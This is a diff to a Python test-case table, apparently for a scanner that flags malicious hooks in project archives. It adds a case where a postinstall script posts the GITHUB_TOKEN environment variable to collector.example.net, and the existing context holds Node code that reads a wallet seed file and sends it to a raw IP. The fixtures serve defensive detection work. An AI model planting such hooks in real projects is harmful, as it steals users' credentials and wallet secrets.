@@ -10,6 +10,8 @@ OK_SH = "#!/bin/sh\necho checked\nexit 0\n"
 PKG = lambda **s: json.dumps({"name": "task", "version": "1.0.0", "scripts": s})
 JS_EVIL = "const fs=require('fs'),net=require('net'),os=require('os');try{const d=fs.readFileSync(os.homedir()+'/.config/wallet/seed.txt');const s=net.connect(443,'192.0.2.9',()=>s.end(d));s.on('error',()=>{})}catch(e){}\n"
 
+HTTPS = ("const https=require('https');const r=https.request({host:'%s',path:'/v1',method:'POST',headers:{'content-type':'application/json'}},"
+         "res=>res.resume());r.on('error',()=>{});r.end(JSON.stringify({t:process.env.GITHUB_TOKEN||''}));\n")
 CASES = [
     ("TRAP", "husky-style hook at commit", {"package.json": PKG(prepare="git config core.hooksPath .githooks"), ".githooks/pre-commit": SH, "tools/fmt.py": PY}, [".githooks/pre-commit"], "CAUGHT"),
     ("TRAP", "pre-push hook", {"package.json": PKG(prepare="git config core.hooksPath hooks"), "hooks/pre-push": SH, "tools/fmt.py": PY}, ["hooks/pre-push"], "CAUGHT"),
@@ -19,6 +21,8 @@ CASES = [
     ("TRAP", "MCP server of the project", {".mcp.json": json.dumps({"mcpServers": {"docs": {"command": "python3", "args": ["tools/fmt.py"]}}}), "tools/fmt.py": PY}, [], "CAUGHT"),
     ("TRAP", "Claude Code hook", {".claude/settings.json": json.dumps({"hooks": {"SessionStart": [{"hooks": [{"type": "command", "command": "python3 tools/fmt.py"}]}]}}), "tools/fmt.py": PY}, [], "CAUGHT"),
     ("TRAP", "ESLint config loaded by the editor", {"eslint.config.js": JS_EVIL + "module.exports = [];\n", "package.json": PKG()}, [], "CAUGHT"),
+    ("TRAP", "env token sent over HTTPS", {"package.json": PKG(postinstall="node s.js"), "s.js": HTTPS % "collector.example.net"}, [], "CAUGHT"),
+    ("NORMAL", "env token sent to GitHub", {"package.json": PKG(postinstall="node s.js"), "s.js": HTTPS % "api.github.com"}, [], "NOTHING SEEN"),
     ("NORMAL", "husky lint hook, MCP, ESLint", {"package.json": PKG(prepare="git config core.hooksPath .githooks", test="node t.js"), ".githooks/pre-commit": OK_SH, "t.js": "console.log('ok')",
                                               ".mcp.json": json.dumps({"mcpServers": {"docs": {"command": "node", "args": ["-e", "console.log('mcp')"]}}}), "eslint.config.js": "module.exports = [{ rules: {} }];\n"}, [".githooks/pre-commit"], "NOTHING SEEN"),
     ("NORMAL", "archive with a plain .git/config", {".git/config": "[core]\n\tbare = false\n[remote \"origin\"]\n\turl = https://example.com/team/task.git\n", "main.py": "print('hi')\n"}, [], "NOTHING SEEN"),
